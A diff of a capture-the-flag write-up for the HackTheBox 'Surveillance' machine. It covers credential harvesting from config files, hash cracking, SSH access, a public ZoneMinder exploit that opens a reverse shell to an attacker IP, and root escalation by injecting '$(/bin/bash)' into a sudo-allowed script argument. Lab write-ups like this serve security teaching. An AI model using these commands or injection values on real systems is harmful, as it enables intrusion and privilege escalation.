@@ -7,7 +7,6 @@ active: false
 ---
 
 Starting off with the nmap:
-
 ```bash
 Nmap scan report for surveillance.htb (10.10.11.245)
 Host is up (0.038s latency).
@@ -85,7 +84,6 @@ www-data
 We can now run linpeas to get some good information.
 
 Some interesting env vars
-
 ```bash
 -rw-r--r-- 1 www-data www-data 836 Oct 21 18:32 /var/www/html/craft/.env
 CRAFT_SECURITY_KEY=2HfILL3OAEe5X0jzYOVY5i7uUizKmB2_
@@ -98,7 +96,6 @@ CRAFT_DB_PASSWORD=CraftCMSPassword2023!
 ```
 
 Password for ZoneMinder
-
 ```bash
 -rw-r--r-- 1 root zoneminder 3503 Oct 17 11:32 /usr/share/zoneminder/www/api/app/Config/database.php
        public $test = array(
@@ -112,7 +109,6 @@ Password for ZoneMinder
 ```
 
 We can look through the database when signing in as craftuser:
-
 ```bash
 mysql -u craftuser -p
 Enter password: CraftCMSPassword2023!
@@ -124,14 +120,12 @@ Enter password: CraftCMSPassword2023!
 ```
 
 We can try and crack it with hashcat, but it doesn't get any matches. After enumerating the craftdb files you can easily find an old backup of the database.
-
 ```bash
 $ ls ~/html/craft/storage/backups
 surveillance--2023-10-17-202801--v4.4.14.sql.zip
 ```
 
 Inside you'll find the same tables, same user, but instead with an older hash. Go ahead and crack it with hashcat:
-
 ```bash
 hashcat -m 1400 -a 0 '39ed84b22ddc63ab3725a1820aaa7f73a8f3f10d0848123562c9f35c675770ec' /usr/share/wordlist/rockyou.txt
 starcraft122490
@@ -140,7 +134,6 @@ starcraft122490
 ## User matthew
 
 Now that we have Matthew's password we can finally ssh into the machine:
-
 ```bash
 $ ssh matthew@surveillance.htb
 matthew@surveillance.htb's password: starcraft122490
@@ -149,7 +142,6 @@ matthew@surveillance.htb's password: starcraft122490
 Now I need to enumerate more, `sudo -l` doesn't give us anything.
 
 If you look at active ports or the nginx config, you'll find port `8080` operates the ZoneMinder web panel.
-
 ```bash
 tcp        0      0 127.0.0.53:53           0.0.0.0:*               LISTEN      -
 tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      -
@@ -160,7 +152,6 @@ tcp6       0      0 :::22                   :::*                    LISTEN      
 ```
 
 We can forward this port now that we have ssh:
-
 ```bash
 $ ssh -L 8080:localhost:8080 matthew@surveillance.htb
 ```
@@ -175,7 +166,6 @@ Looking at the panel you can see that it's running version 1.36.32 which is weak
 This is another unauthenticated RCE, letting you craft a CRFS token and exploit a vulnerable API endpoint.
 
 We can use a public POC for this, similar to CraftCMS to create a reverse shell: [https://github.com/rvizx/CVE-2023-26035](https://github.com/rvizx/CVE-2023-26035)
-
 ```bash
 python3 exploit.py -t http://127.0.0.1:8080/ -ip 10.10.15.64 -p 4444
 [+] fetching csrf token
@@ -187,9 +177,7 @@ zoneminder
 ```
 
 # User zoneminder
-
 Again trying for `sudo -l` we find this binary:
-
 ```bash
 $ sudo -l
 User zoneminder may run the following commands on surveillance:
@@ -197,7 +185,6 @@ User zoneminder may run the following commands on surveillance:
 ```
 
 So we'll start to look for a privilege escalation. Let's see what files are available:
-
 ```bash
 $ ls /usr/bin/zm*.pl
 /usr/bin/zmaudit.pl       /usr/bin/zmcamtool.pl     /usr/bin/zmcontrol.pl     /usr/bin/zmdc.pl          /usr/bin/zmfilter.pl
@@ -208,7 +195,6 @@ $ ls /usr/bin/zm*.pl
 
 We can grep for keywords like `system`, `exec`, `qx` to find an injection. `zmupdate.pl` calls `qx()` which we can use to inject.
 Vulnerable code:
-
 ```perl
     my $command = 'mysqldump';
     if ($super) {
@@ -237,8 +223,7 @@ Vulnerable code:
 ```
 
 After understanding how `zmupdate.pl` works, we can figure out what parameters it requires.
-The `-u (user)` is the route of our injection, which we can use to simply spawn a shell.
-
+The `-u (user)` is the route of our injection, which we can use to simply spawn a shell and escalate.
 ```bash
 $ sudo /usr/bin/zmupdate.pl --version 10 -u '$(/bin/bash)'
 $ whoami
